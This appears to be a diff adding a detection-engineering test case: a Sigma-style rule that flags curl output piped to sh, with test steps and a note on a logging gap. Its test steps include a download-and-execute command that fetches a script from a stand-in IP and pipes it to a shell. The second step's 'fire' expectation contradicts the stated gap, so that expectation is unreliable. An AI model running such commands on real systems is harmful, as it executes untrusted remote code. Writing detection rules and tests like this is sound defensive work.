@@ -1,0 +1,27 @@
+id: download-piped-to-shell
+title: Download piped to a shell
+attack: T1059.004
+summary: A process_creation rule that looks for curl and a pipe to sh in one command line.
+gap: The shell runs each side of a pipe as its own program, so execve records hold "curl -s ..." and "sh" but not the pipe. The rule only sees it when another program passes the whole line to sh -c
+steps:
+  - run: sh -c 'curl -s http://198.51.100.7/i.sh | sh'
+    expect: fire
+    note: Run through sh -c, as a cron job or a web shell would
+  - run: curl -s http://198.51.100.7/i.sh | sh
+    expect: fire
+    note: Typed at an interactive shell
+  - run: curl --version
+    expect: silent
+rule: |
+  title: Curl Output Piped To A Shell
+  status: experimental
+  logsource:
+      product: linux
+      category: process_creation
+  detection:
+      selection:
+          CommandLine|contains|all:
+              - 'curl '
+              - '| sh'
+      condition: selection
+  level: high
